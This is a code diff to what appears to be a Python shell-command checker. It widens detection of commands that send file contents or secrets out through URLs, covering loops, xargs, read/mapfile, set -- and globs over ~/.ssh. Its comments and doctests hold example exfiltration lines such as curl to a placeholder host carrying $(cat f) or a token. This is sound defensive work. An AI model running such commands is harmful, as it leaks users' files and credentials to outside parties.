@@ -2346,6 +2346,10 @@ def _judge_command(words: Sequence[str], *, depth: int) -> str:
             remote = remote[1:]
         text = " ".join(remote)
         return _computed(text) or _reparsed(text, remote, depth=depth)
+    if name in ("for", "select") and "do" in args[1:]:
+        # `for x do curl ...` (no `;`): what follows `do` is a command (#330 review)
+        if reason := _command_effect(args[args.index("do", 1) + 1 :], depth=depth):
+            return reason
     if name in ("for", "select") and args and RUNS_PROGRAM_ENV.match(args[0] + "="):
         # `for PATH in .; do git status; done`: the loop assigns it (#289 review)
         return f"{name} {args[0]} (the loop assigns a variable that runs a program)"
@@ -4306,9 +4310,12 @@ _CREDENTIAL_VAR = re.compile(
 
 #: Command substitutions that name a commit, a file or a date, not a secret: in a URL they
 #: are a read (``.../commits/$(git rev-parse HEAD)/status``).
+#: A glob in one (``basename ~/.ssh/*``) would print a listing, and ``date -f FILE`` prints a
+#: file's lines (#330), so neither is a name.
 _NAMING_SUBST = re.compile(
-    r"\s*(?:git\s+(?:rev-parse|branch\s+--show-current|describe)|basename|dirname|date|pwd)"
-    r"\b(?:[^`$;&|<>()\n\r]|\$\{?(?:PWD|HOME)\}?)*"
+    r"\s*(?:git\s+(?:rev-parse|branch\s+--show-current|describe)|basename|dirname|pwd"
+    r"|date(?![^\n]*\s(?:-[A-Za-z]*f|--file)))"
+    r"\b(?:[^`$;&|<>()\n\r*?\[]|\$\{?(?:PWD|HOME)\}?)*"
 )
 
 
@@ -4324,6 +4331,8 @@ def _url_carries_data(url: str, *, credentials: bool = True) -> bool:
     >>> _url_carries_data("$BASE/x?page=$p"), _url_carries_data("https://h/c/$(git rev-parse HEAD)")
     (False, False)
     """
+    if XARGS_INPUT in url:  # `cat f | xargs -I{} curl ".../?d={}"`: the input (#330)
+        return True
     bodies = _substitutions(url)
     if url.endswith("$"):  # an unquoted `$(...)`: the word was cut at its `(`
         # every `$(...)` from here to the end of the line: the words after the first
@@ -4340,7 +4349,7 @@ def _url_carries_data(url: str, *, credentials: bool = True) -> bool:
         return False
     if "`" in url or (credentials and _CREDENTIAL_VAR.search(url)):
         return True
-    if set(_VAR_REF.findall(url)) & _tainted_names(_LEVEL.get()):
+    if _refs(url) & _tainted_names(_LEVEL.get()):
         return True  # `X=$(cat f); curl "https://e/?d=$X"` (#315)
     return any(not _NAMING_SUBST.fullmatch(body) for body in bodies)
 
@@ -4356,9 +4365,38 @@ _TAINT_ASSIGNMENT = re.compile(
     r"|[^\s;&|]*)"
 )
 _READS_INTO = re.compile(
-    r"\b(?:read|mapfile|readarray)\b([^;&|\n]*)|\bprintf\s+-v\s*([A-Za-z_]\w*)"
+    r"\b(read|mapfile|readarray)\b([^;&|\n]*)"
+    r"|\bprintf\s+-v\s*['\"]?([A-Za-z_]\w*)"
 )
+#: Where ``read`` and ``mapfile`` put the input when given no name.
+_READ_DEFAULT = {"read": "REPLY", "mapfile": "MAPFILE", "readarray": "MAPFILE"}
+#: Their options that take a value that is not a name (``read -p PROMPT``).
+_READ_VALUE_OPTIONS = {"read": "dinNptu", "mapfile": "CcdnOsu", "readarray": "CcdnOsu"}
 _FOR_WORDS = re.compile(r"\b(?:for|select)\s+([A-Za-z_]\w*)\s+in\b([^;\n]*)")
+#: ``for x; do`` / ``for x do``: the loop runs over the positional parameters.
+_FOR_POSITIONAL = re.compile(r"\b(?:for|select)\s+([A-Za-z_]\w*)(?:\s*;\s*|\s+)do\b")
+#: ``${X:=value}`` / ``${X=value}`` assign as they expand (``: ${X:=$(cat f)}``).
+_DEFAULT_ASSIGN = re.compile(
+    r"\$\{([A-Za-z_]\w*):?=((?:[^{}]|\{(?:[^{}]|\{[^{}]*\})*\})*)\}"
+)
+#: ``set -- words`` (or ``set words``) sets the positional parameters, named ``@`` here.
+_SET_ARGS = re.compile(
+    r"(?:^|[\s;&|(])set\s+(?:[-+][A-Za-z]+\s+)*"
+    r"(?:--?(?:\s+|$)([^;&|\n]*)|([^-+;&|\n][^;&|\n]*))"
+)
+#: A glob character outside quotes (a word list's ``~/.ssh/*``).
+_UNQUOTED_GLOB = re.compile(r"""^(?:[^'"*?\[]|'[^']*'|"[^"]*")*[*?\[]""")
+#: A reference to a positional parameter (``$1``, ``$@``, ``${*}``).
+_POS_REF = re.compile(r"\$(?:\{[1-9@*]|[1-9@*])")
+
+
+def _refs(text: str) -> set[str]:
+    """The variables *text* expands, with ``@`` for any positional parameter.
+
+    >>> sorted(_refs('a$X/${Y}/$1'))
+    ['@', 'X', 'Y']
+    """
+    return set(_VAR_REF.findall(text)) | ({"@"} if _POS_REF.search(text) else set())
 
 
 def _tainted_names(text: str) -> frozenset[str]:
@@ -4366,23 +4404,50 @@ def _tainted_names(text: str) -> frozenset[str]:
     another such variable (#315): sent anywhere, they send that.
 
     >>> sorted(_tainted_names('X=$(cat f); Y="a$X"; Z=$(git rev-parse HEAD); W=lit'))
-    ['X', 'Y']
+    ['BASH_REMATCH', 'X', 'Y', '_']
     >>> sorted(_tainted_names("read -r line < f; T=$GH_TOKEN; S='$(x)'"))
-    ['T', 'line']
+    ['BASH_REMATCH', 'T', '_', 'line']
     """
     if "=" not in text and not re.search(
-        r"\b(?:read|mapfile|readarray|printf|for|select)\b", text
+        r"\b(?:read|mapfile|readarray|printf|for|select|set)\b", text
     ):
         return frozenset()
     tainted: set[str] = set()
     for found in _READS_INTO.finditer(text):
-        if found.group(2):
-            tainted.add(found.group(2))
+        if found.group(3):
+            tainted.add(found.group(3))
         else:
-            words = re.split(r"[<>]", found.group(1), maxsplit=1)[0].split()
-            tainted |= {w for w in words if re.fullmatch(r"[A-Za-z_]\w*", w)}
+            # every name it sets, quoted or not, or the one it sets given none (#330)
+            segment = re.split(r"[<>]", found.group(2), maxsplit=1)[0]
+            try:
+                words = shlex.split(segment)
+            except ValueError:
+                words = [w.strip("'\"") for w in segment.split()]
+            names, skip = [], False
+            takes = _READ_VALUE_OPTIONS[found.group(1)]
+            for word in words:
+                if skip:
+                    skip = False
+                elif word.startswith("-") and len(word) > 1:
+                    # `-rp PROMPT`: the first letter that takes a value takes the rest
+                    # of the cluster, or the next word when nothing is left (#330)
+                    at = next((i for i, c in enumerate(word[1:], 1) if c in takes), 0)
+                    skip = bool(at) and at == len(word) - 1
+                elif re.fullmatch(r"[A-Za-z_]\w*", word):
+                    names.append(word)
+            tainted |= set(names) or {_READ_DEFAULT[found.group(1)]}
     pairs = [(m.group(1), m.group(2)) for m in _TAINT_ASSIGNMENT.finditer(text)]
-    pairs += [(m.group(1), m.group(2)) for m in _FOR_WORDS.finditer(text)]
+    words = [(m.group(1), m.group(2)) for m in _FOR_WORDS.finditer(text)]
+    words += [("@", m.group(1) or m.group(2) or "") for m in _SET_ARGS.finditer(text)]
+    pairs += words
+    pairs += [(m.group(1), m.group(2)) for m in _DEFAULT_ASSIGN.finditer(text)]
+    pairs += [(m.group(1), '"$@"') for m in _FOR_POSITIONAL.finditer(text)]
+    # a glob in a word list is a listing of files, sent with each word (#330 review)
+    tainted |= {name for name, value in words if _UNQUOTED_GLOB.search(value)}
+    # `$_` is the last word of the command before, BASH_REMATCH what `=~` matched: both
+    # hold what a command printed whenever one ran (#330 review)
+    if any(not _NAMING_SUBST.fullmatch(b) for b in _substitutions(text)) or "`" in text:
+        tainted |= {"_", "BASH_REMATCH"}
 
     def carries(value: str) -> bool:
         if value.startswith("'"):
@@ -4391,7 +4456,7 @@ def _tainted_names(text: str) -> frozenset[str]:
             return True
         if any(not _NAMING_SUBST.fullmatch(b) for b in _substitutions(value)):
             return True
-        return bool(set(_VAR_REF.findall(value)) & tainted)
+        return bool(_refs(value) & tainted)
 
     changed = True
     while changed:
